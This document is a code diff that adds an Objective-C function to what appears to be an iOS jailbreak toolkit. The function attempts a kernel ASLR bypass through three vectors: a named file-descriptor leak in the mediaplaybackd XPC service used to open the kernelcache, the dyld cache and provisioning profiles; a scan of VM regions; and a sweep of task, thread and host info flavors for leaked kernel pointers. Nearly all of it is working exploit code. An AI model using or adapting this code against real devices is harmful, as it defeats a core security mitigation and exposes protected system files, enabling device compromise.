@@ -54287,3 +54287,480 @@ void iosurface_advanced_kaslr(ISRLogBlock log, ISRDoneBlock done) {
         done(results);
     });
 }
+
+#pragma mark - JB85: KASLR via fd leak cache + vm_region + task_info
+
+void iosurface_kaslr_fdleak_vmregion(ISRLogBlock log, ISRDoneBlock done) {
+    dispatch_async(dispatch_get_global_queue(0, 0), ^{
+        atomic_store(&g_isr_stop, false);
+        log(@"JB85: === KASLR: fd leak cache + vm_region + task_info ===");
+        log(@"JB85: Vector A: CVE-2026-112706 fd leak, B: vm_region, C: task/thread/host info");
+
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        int total_kptrs = 0;
+        uint64_t best_leaked = 0;
+
+        unsigned int *p_task = (unsigned int *)dlsym(RTLD_DEFAULT, "mach_task_self_");
+        unsigned int task = *p_task;
+
+        // =====================================================================
+        // VECTOR A: CVE-2026-112706 fd leak for dyld_shared_cache / kernelcache
+        // =====================================================================
+        log(@"JB85: === Vector A: fd leak via mediaplaybackd XPC ===");
+
+        int pA_fds = 0;
+        int pA_kptrs = 0;
+        int pA_streams = 0;
+
+        void *cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia", RTLD_NOW | RTLD_LOCAL);
+        if (!cm) {
+            log(@"JB85-A: FAIL dlopen CoreMedia");
+            results[@"vecA_error"] = @"dlopen_fail";
+        }
+
+        typedef int (*fn_fig_basic)(uint32_t, uint64_t, void **);
+        typedef int (*fn_fig_begin)(void *);
+        typedef int (*fn_fig_comp)(void *, void **);
+        typedef int (*fn_fig_recip)(void *, void *, const char *, void **);
+        typedef int (*fn_fig_seturl)(void *, const char *, void *);
+
+        typedef void *(*fn_xconn_create)(const char *, void *, uint64_t);
+        typedef void (*fn_xset_eh)(void *, void (^)(void *));
+        typedef void (*fn_xresume)(void *);
+        typedef void (*fn_xsend_reply)(void *, void *, void *, void (^)(void *));
+        typedef void *(*fn_xget_val)(void *, const char *);
+        typedef uint64_t (*fn_xget_u64)(void *, const char *);
+        typedef void (*fn_xset_u64)(void *, const char *, uint64_t);
+        typedef int (*fn_xdup_fd)(void *, const char *);
+        typedef int64_t (*fn_xget_i64)(void *, const char *);
+        typedef void *(*fn_xget_type)(void *);
+        typedef const char *(*fn_xtype_name)(void *);
+        typedef void (*fn_xretain)(void *);
+        typedef void (*fn_xrelease)(void *);
+
+        fn_fig_basic fBasic = cm ? (fn_fig_basic)dlsym(cm, "FigXPCCreateBasicMessage") : NULL;
+        fn_fig_begin fBegin = cm ? (fn_fig_begin)dlsym(cm, "FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1") : NULL;
+        fn_fig_comp fComp = cm ? (fn_fig_comp)dlsym(cm, "FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2") : NULL;
+        fn_fig_recip fRecip = cm ? (fn_fig_recip)dlsym(cm, "FigMemoryRecipientCreateWithXPCMessage1AndUpdateXPCMessage2") : NULL;
+        fn_fig_seturl fSetURL = cm ? (fn_fig_seturl)dlsym(cm, "FigXPCMessageSetCFURL") : NULL;
+
+        fn_xconn_create xConnCreate = (fn_xconn_create)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
+        fn_xset_eh xSetEH = (fn_xset_eh)dlsym(RTLD_DEFAULT, "xpc_connection_set_event_handler");
+        fn_xresume xResume = (fn_xresume)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
+        fn_xsend_reply xSendReply = (fn_xsend_reply)dlsym(RTLD_DEFAULT, "xpc_connection_send_message_with_reply");
+        fn_xget_val xGetVal = (fn_xget_val)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_value");
+        fn_xget_u64 xGetU64 = (fn_xget_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_uint64");
+        fn_xset_u64 xSetU64 = (fn_xset_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_uint64");
+        fn_xdup_fd xDupFd = (fn_xdup_fd)dlsym(RTLD_DEFAULT, "xpc_dictionary_dup_fd");
+        fn_xget_i64 xGetI64 = (fn_xget_i64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_int64");
+        fn_xget_type xGetType = (fn_xget_type)dlsym(RTLD_DEFAULT, "xpc_get_type");
+        fn_xtype_name xTypeName = (fn_xtype_name)dlsym(RTLD_DEFAULT, "xpc_type_get_name");
+        fn_xretain xRetain = (fn_xretain)dlsym(RTLD_DEFAULT, "xpc_retain");
+        fn_xrelease xRelease = (fn_xrelease)dlsym(RTLD_DEFAULT, "xpc_release");
+
+        log([NSString stringWithFormat:@"JB85-A: fBasic=%p fSetURL=%p xConnCreate=%p xDupFd=%p", fBasic, fSetURL, xConnCreate, xDupFd]);
+
+        if (cm && fBasic && fSetURL && xConnCreate && xSetEH && xResume && xSendReply && xGetVal && xRetain && xRelease) {
+            void *xconn = xConnCreate("com.apple.coremedia.mediaplaybackd.bytestream.xpc", NULL, 0);
+            if (!xconn) {
+                log(@"JB85-A: FAIL xpc_connection_create returned NULL");
+            } else {
+                xSetEH(xconn, ^(void *obj) { (void)obj; });
+                xResume(xconn);
+                log(@"JB85-A: XPC connection created and resumed");
+
+                // Memory-origin handshake
+                void *rp1Msg = NULL;
+                int rp1Cr = fBasic(0x2e727031, 0, &rp1Msg);
+                if (rp1Cr == 0 && rp1Msg) {
+                    dispatch_semaphore_t sem1 = dispatch_semaphore_create(0);
+                    __block void *r1 = NULL;
+                    __block NSString *t1 = @"?";
+                    xSendReply(xconn, rp1Msg, NULL, ^(void *obj) {
+                        if (!obj) { dispatch_semaphore_signal(sem1); return; }
+                        if (xGetType && xTypeName) {
+                            void *tp = xGetType(obj);
+                            if (tp) { const char *n = xTypeName(tp); if (n) t1 = [NSString stringWithUTF8String:n]; }
+                        }
+                        if ([t1 isEqualToString:@"dictionary"]) { xRetain(obj); r1 = obj; }
+                        dispatch_semaphore_signal(sem1);
+                    });
+                    dispatch_semaphore_wait(sem1, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                    log([NSString stringWithFormat:@"JB85-A: .rp1 reply=%@", t1]);
+                    xRelease(rp1Msg);
+
+                    if (r1 && [t1 isEqualToString:@"dictionary"] && fRecip) {
+                        void *rp2Msg = NULL;
+                        int rp2Cr = fBasic(0x2e727032, 0, &rp2Msg);
+                        if (rp2Cr == 0 && rp2Msg) {
+                            void *recip = NULL;
+                            fRecip(r1, rp2Msg, "mconf", &recip);
+                            dispatch_semaphore_t sem2 = dispatch_semaphore_create(0);
+                            xSendReply(xconn, rp2Msg, NULL, ^(void *obj) {
+                                dispatch_semaphore_signal(sem2);
+                            });
+                            dispatch_semaphore_wait(sem2, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                            xRelease(rp2Msg);
+                        }
+                        xRelease(r1);
+                        r1 = NULL;
+                    }
+                    if (r1) xRelease(r1);
+
+                    void *orgMsg = NULL;
+                    int orgCr = fBasic(0x2e6f7267, 0, &orgMsg);
+                    if (orgCr == 0 && orgMsg) {
+                        if (fBegin) fBegin(orgMsg);
+                        dispatch_semaphore_t sem3 = dispatch_semaphore_create(0);
+                        __block void *orReply = NULL;
+                        __block NSString *orType = @"?";
+                        xSendReply(xconn, orgMsg, NULL, ^(void *obj) {
+                            if (!obj) { dispatch_semaphore_signal(sem3); return; }
+                            if (xGetType && xTypeName) {
+                                void *tp = xGetType(obj);
+                                if (tp) { const char *n = xTypeName(tp); if (n) orType = [NSString stringWithUTF8String:n]; }
+                            }
+                            if ([orType isEqualToString:@"dictionary"]) { xRetain(obj); orReply = obj; }
+                            dispatch_semaphore_signal(sem3);
+                        });
+                        dispatch_semaphore_wait(sem3, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                        log([NSString stringWithFormat:@"JB85-A: .org reply=%@", orType]);
+                        if (orReply && fComp) { void *origin = NULL; fComp(orReply, &origin); }
+                        if (orReply) xRelease(orReply);
+                        xRelease(orgMsg);
+                    }
+                }
+                log(@"JB85-A: Handshake done, probing cache paths...");
+
+                // Probe each path via "Curl" opcode
+                NSArray *cachePaths = @[
+                    @"/System/Library/dyld/dyld_shared_cache_arm64e",
+                    @"/System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64e",
+                    @"/private/var/db/dyld/dyld_shared_cache_arm64e",
+                    @"/System/Cryptexes/OS/System/Library/dyld/dyld_shared_cache_arm64e",
+                    @"/System/Library/Caches/com.apple.kernelcaches/kernelcache",
+                    @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles",
+                    @"/private/var/MobileDevice/ProvisioningProfiles",
+                    @"/System/Library/dyld/dyld_shared_cache_arm64",
+                ];
+
+                for (NSUInteger pi = 0; pi < cachePaths.count && !isr_stopped(); pi++) {
+                    NSString *path = cachePaths[pi];
+                    NSString *tag = [NSString stringWithFormat:@"c%lu", (unsigned long)pi];
+                    CFURLRef cfURL = (__bridge CFURLRef)[NSURL fileURLWithPath:path];
+
+                    void *msg = NULL;
+                    int cr = fBasic(0x4375726c, 0, &msg);
+                    if (cr != 0 || !msg) continue;
+
+                    fSetURL(msg, "CreationURL", (void *)cfURL);
+                    if (xSetU64) xSetU64(msg, "FileOpenOptions", 0);
+
+                    dispatch_semaphore_t semP = dispatch_semaphore_create(0);
+                    __block void *rp = NULL;
+                    __block NSString *rt = @"?";
+                    xSendReply(xconn, msg, NULL, ^(void *obj) {
+                        if (!obj) { dispatch_semaphore_signal(semP); return; }
+                        if (xGetType && xTypeName) {
+                            void *tp = xGetType(obj);
+                            if (tp) { const char *n = xTypeName(tp); if (n) rt = [NSString stringWithUTF8String:n]; }
+                        }
+                        if ([rt isEqualToString:@"dictionary"]) { xRetain(obj); rp = obj; }
+                        dispatch_semaphore_signal(semP);
+                    });
+                    long w = dispatch_semaphore_wait(semP, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                    xRelease(msg);
+
+                    if (w != 0 || ![rt isEqualToString:@"dictionary"] || !rp) {
+                        log([NSString stringWithFormat:@"JB85-A: [%@] DENIED type=%@ %@", tag, rt, path]);
+                        if (rp) xRelease(rp);
+                        continue;
+                    }
+
+                    void *details = xGetVal(rp, "ByteStreamDetails");
+                    if (!details) {
+                        int64_t err = xGetI64 ? xGetI64(rp, ".ErrorReturn") : 0;
+                        log([NSString stringWithFormat:@"JB85-A: [%@] NO_STREAM err=%lld %@", tag, (long long)err, path]);
+                        xRelease(rp);
+                        continue;
+                    }
+
+                    pA_streams++;
+                    uint64_t entireLen = xGetU64 ? xGetU64(details, "EntireLength") : 0;
+                    log([NSString stringWithFormat:@"JB85-A: [%@] STREAM len=%llu %@", tag, entireLen, path]);
+
+                    int fd = xDupFd ? xDupFd(details, "FileDescriptor") : -1;
+                    if (fd >= 0) {
+                        pA_fds++;
+                        struct stat st;
+                        fstat(fd, &st);
+                        log([NSString stringWithFormat:@"JB85-A: [%@] FD=%d size=%lld", tag, fd, (long long)st.st_size]);
+                        results[[NSString stringWithFormat:@"fdleak_%@_path", tag]] = path;
+                        results[[NSString stringWithFormat:@"fdleak_%@_size", tag]] = @(st.st_size);
+
+                        size_t readSz = 8192;
+                        if ((size_t)st.st_size < readSz) readSz = (size_t)st.st_size;
+                        uint8_t *hdr = (uint8_t *)malloc(readSz);
+                        if (hdr) {
+                            ssize_t rd = pread(fd, hdr, readSz, 0);
+                            if (rd > 0) {
+                                if (rd >= 16 && memcmp(hdr, "dyld_v1", 7) == 0) {
+                                    log([NSString stringWithFormat:@"JB85-A: [%@] CACHE FOUND magic=dyld_v1", tag]);
+                                    results[@"cache_found"] = @YES;
+                                }
+                                uint32_t magic = 0;
+                                if (rd >= 4) magic = *(uint32_t *)hdr;
+                                if (magic == 0xFEEDFACF) {
+                                    log([NSString stringWithFormat:@"JB85-A: [%@] MachO64", tag]);
+                                } else if (magic == 0xBEBAFECA) {
+                                    log([NSString stringWithFormat:@"JB85-A: [%@] FatBinary", tag]);
+                                }
+
+                                uint64_t *words = (uint64_t *)hdr;
+                                for (ssize_t wi = 0; wi < rd / 8; wi++) {
+                                    uint64_t val = words[wi];
+                                    if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                        pA_kptrs++;
+                                        total_kptrs++;
+                                        if (!best_leaked) best_leaked = val;
+                                        log([NSString stringWithFormat:@"JB85-A: [%@] KPTR +0x%zx = 0x%llx", tag, (size_t)(wi*8), val]);
+                                    }
+                                }
+
+                                if (rd >= 0x140 && memcmp(hdr, "dyld_v1", 7) == 0) {
+                                    uint64_t slideOff = *(uint64_t *)(hdr + 0x138);
+                                    uint64_t slideSz = *(uint64_t *)(hdr + 0x140);
+                                    log([NSString stringWithFormat:@"JB85-A: [%@] slideInfo off=0x%llx sz=0x%llx", tag, slideOff, slideSz]);
+                                    if (slideOff > 0 && slideSz > 0 && slideSz < 0x10000) {
+                                        uint8_t *sb = (uint8_t *)malloc((size_t)slideSz);
+                                        if (sb) {
+                                            ssize_t srd = pread(fd, sb, (size_t)slideSz, (off_t)slideOff);
+                                            if (srd > 0) {
+                                                uint64_t *sw = (uint64_t *)sb;
+                                                for (ssize_t si = 0; si < srd / 8; si++) {
+                                                    uint64_t val = sw[si];
+                                                    if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                                        pA_kptrs++;
+                                                        total_kptrs++;
+                                                        if (!best_leaked) best_leaked = val;
+                                                        log([NSString stringWithFormat:@"JB85-A: [%@] KPTR slide+0x%zx = 0x%llx", tag, (size_t)(si*8), val]);
+                                                    }
+                                                }
+                                            }
+                                            free(sb);
+                                        }
+                                    }
+                                }
+                            }
+                            free(hdr);
+                        }
+                        close(fd);
+                    } else {
+                        log([NSString stringWithFormat:@"JB85-A: [%@] STREAM but no fd", tag]);
+                    }
+
+                    uint64_t oid = xGetU64 ? xGetU64(details, "ObjectID") : 0;
+                    void *mD = NULL;
+                    int dCr = fBasic(0x646f6f6d, oid, &mD);
+                    if (dCr == 0 && mD) {
+                        dispatch_semaphore_t semD = dispatch_semaphore_create(0);
+                        xSendReply(xconn, mD, NULL, ^(void *obj) {
+                            dispatch_semaphore_signal(semD);
+                        });
+                        dispatch_semaphore_wait(semD, dispatch_time(DISPATCH_TIME_NOW, 4LL * NSEC_PER_SEC));
+                        xRelease(mD);
+                    }
+                    xRelease(rp);
+                }
+
+                xRelease(xconn);
+            }
+        } else {
+            log(@"JB85-A: Critical XPC/CoreMedia symbols missing, skipped");
+        }
+
+        results[@"vecA_fds"] = @(pA_fds);
+        results[@"vecA_streams"] = @(pA_streams);
+        results[@"vecA_kptrs"] = @(pA_kptrs);
+        log([NSString stringWithFormat:@"JB85-A: Done. streams=%d fds=%d kptrs=%d", pA_streams, pA_fds, pA_kptrs]);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // =====================================================================
+        // VECTOR B: vm_region_recurse — walk VM space for kernel info leaks
+        // =====================================================================
+        log(@"JB85: === Vector B: vm_region_recurse scan ===");
+
+        int pB_regions = 0;
+        int pB_kptrs = 0;
+
+        typedef int (*vm_region_recurse_fn)(unsigned int, uint64_t *, uint64_t *, uint32_t, void *, unsigned int *);
+        vm_region_recurse_fn sym_vmrr = (vm_region_recurse_fn)dlsym(RTLD_DEFAULT, "mach_vm_region_recurse");
+
+        if (sym_vmrr) {
+            uint64_t addr = 0;
+            while (!isr_stopped() && pB_regions < 2000) {
+                uint64_t rsize = 0;
+                uint32_t depth = 0;
+                uint8_t info[128];
+                memset(info, 0, sizeof(info));
+                unsigned int count = 32;
+
+                int kr = sym_vmrr(task, &addr, &rsize, depth, info, &count);
+                if (kr != 0) break;
+
+                pB_regions++;
+
+                uint64_t *info64 = (uint64_t *)info;
+                int nw = (int)(count * 4) / 8;
+                for (int i = 0; i < nw; i++) {
+                    uint64_t val = info64[i];
+                    if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                        pB_kptrs++;
+                        total_kptrs++;
+                        if (!best_leaked) best_leaked = val;
+                        log([NSString stringWithFormat:@"JB85-B: KPTR region addr=0x%llx info[%d]=0x%llx", addr, i, val]);
+                    }
+                }
+
+                uint32_t prot = *(uint32_t *)(info + 8);
+                uint32_t maxprot = *(uint32_t *)(info + 12);
+                if (pB_regions <= 10 || pB_regions % 200 == 0) {
+                    log([NSString stringWithFormat:@"JB85-B: region[%d] addr=0x%llx sz=0x%llx prot=%x max=%x", pB_regions, addr, rsize, prot, maxprot]);
+                }
+
+                if (rsize == 0) rsize = 0x1000;
+                addr += rsize;
+                if (addr < rsize) break;
+            }
+        } else {
+            log(@"JB85-B: mach_vm_region_recurse not found");
+        }
+
+        results[@"vecB_regions"] = @(pB_regions);
+        results[@"vecB_kptrs"] = @(pB_kptrs);
+        log([NSString stringWithFormat:@"JB85-B: Done. regions=%d kptrs=%d", pB_regions, pB_kptrs]);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // =====================================================================
+        // VECTOR C: task_info + thread_info + host_info flavor enumeration
+        // =====================================================================
+        log(@"JB85: === Vector C: task/thread/host info flavors ===");
+
+        int pC_kptrs = 0;
+        int pC_flavors = 0;
+
+        typedef int (*task_info_fn)(unsigned int, uint32_t, void *, unsigned int *);
+        typedef int (*thread_info_fn)(unsigned int, uint32_t, void *, unsigned int *);
+        typedef int (*host_info_fn)(unsigned int, uint32_t, void *, unsigned int *);
+        typedef unsigned int (*mach_host_self_fn)(void);
+        typedef unsigned int (*mach_thread_self_fn)(void);
+
+        task_info_fn sym_tinfo = (task_info_fn)dlsym(RTLD_DEFAULT, "task_info");
+        thread_info_fn sym_thinfo = (thread_info_fn)dlsym(RTLD_DEFAULT, "thread_info");
+        host_info_fn sym_hinfo = (host_info_fn)dlsym(RTLD_DEFAULT, "host_info");
+        mach_host_self_fn sym_hself = (mach_host_self_fn)dlsym(RTLD_DEFAULT, "mach_host_self");
+        mach_thread_self_fn sym_thself = (mach_thread_self_fn)dlsym(RTLD_DEFAULT, "mach_thread_self");
+
+        if (sym_tinfo) {
+            log(@"JB85-C: Scanning task_info flavors 1-50...");
+            for (uint32_t flavor = 1; flavor <= 50 && !isr_stopped(); flavor++) {
+                uint8_t buf[1024];
+                memset(buf, 0, sizeof(buf));
+                unsigned int cnt = sizeof(buf) / 4;
+                int kr = sym_tinfo(task, flavor, (void *)buf, &cnt);
+                if (kr == 0 && cnt > 0) {
+                    pC_flavors++;
+                    uint64_t *words = (uint64_t *)buf;
+                    int nw = (int)(cnt * 4) / 8;
+                    int found = 0;
+                    for (int i = 0; i < nw; i++) {
+                        uint64_t val = words[i];
+                        if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                            pC_kptrs++;
+                            total_kptrs++;
+                            found++;
+                            if (!best_leaked) best_leaked = val;
+                            log([NSString stringWithFormat:@"JB85-C: KPTR task flavor=%u [%d]=0x%llx", flavor, i, val]);
+                        }
+                    }
+                    if (!found) {
+                        log([NSString stringWithFormat:@"JB85-C: task flavor=%u OK %u words 0 kptrs", flavor, cnt]);
+                    }
+                }
+            }
+        }
+
+        if (sym_thinfo && sym_thself && !isr_stopped()) {
+            log(@"JB85-C: Scanning thread_info flavors 1-20...");
+            unsigned int thread = sym_thself();
+            for (uint32_t flavor = 1; flavor <= 20 && !isr_stopped(); flavor++) {
+                uint8_t buf[512];
+                memset(buf, 0, sizeof(buf));
+                unsigned int cnt = sizeof(buf) / 4;
+                int kr = sym_thinfo(thread, flavor, (void *)buf, &cnt);
+                if (kr == 0 && cnt > 0) {
+                    pC_flavors++;
+                    uint64_t *words = (uint64_t *)buf;
+                    int nw = (int)(cnt * 4) / 8;
+                    for (int i = 0; i < nw; i++) {
+                        uint64_t val = words[i];
+                        if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                            pC_kptrs++;
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = val;
+                            log([NSString stringWithFormat:@"JB85-C: KPTR thread flavor=%u [%d]=0x%llx", flavor, i, val]);
+                        }
+                    }
+                }
+            }
+        }
+
+        if (sym_hinfo && sym_hself && !isr_stopped()) {
+            log(@"JB85-C: Scanning host_info flavors 1-20...");
+            unsigned int host = sym_hself();
+            for (uint32_t flavor = 1; flavor <= 20 && !isr_stopped(); flavor++) {
+                uint8_t buf[512];
+                memset(buf, 0, sizeof(buf));
+                unsigned int cnt = sizeof(buf) / 4;
+                int kr = sym_hinfo(host, flavor, (void *)buf, &cnt);
+                if (kr == 0 && cnt > 0) {
+                    pC_flavors++;
+                    uint64_t *words = (uint64_t *)buf;
+                    int nw = (int)(cnt * 4) / 8;
+                    for (int i = 0; i < nw; i++) {
+                        uint64_t val = words[i];
+                        if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                            pC_kptrs++;
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = val;
+                            log([NSString stringWithFormat:@"JB85-C: KPTR host flavor=%u [%d]=0x%llx", flavor, i, val]);
+                        }
+                    }
+                }
+            }
+        }
+
+        results[@"vecC_flavors"] = @(pC_flavors);
+        results[@"vecC_kptrs"] = @(pC_kptrs);
+        log([NSString stringWithFormat:@"JB85-C: Done. flavors=%d kptrs=%d", pC_flavors, pC_kptrs]);
+
+        // =====================================================================
+        // VERDICT
+        // =====================================================================
+        NSString *verdict;
+        if (total_kptrs > 0) {
+            verdict = [NSString stringWithFormat:@"KASLR_%d_kptrs_A%d_B%d_C%d", total_kptrs, pA_kptrs, pB_kptrs, pC_kptrs];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_KASLR_A%d_B%d_C%d", pA_fds, pB_regions, pC_flavors];
+        }
+
+        results[@"verdict"] = verdict;
+        results[@"total_kptrs"] = @(total_kptrs);
+        if (best_leaked) results[@"leaked"] = [NSString stringWithFormat:@"0x%llx", best_leaked];
+        log([NSString stringWithFormat:@"JB85: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB85-kaslr-checkpoint.json", results);
+        done(results);
+    });
+}
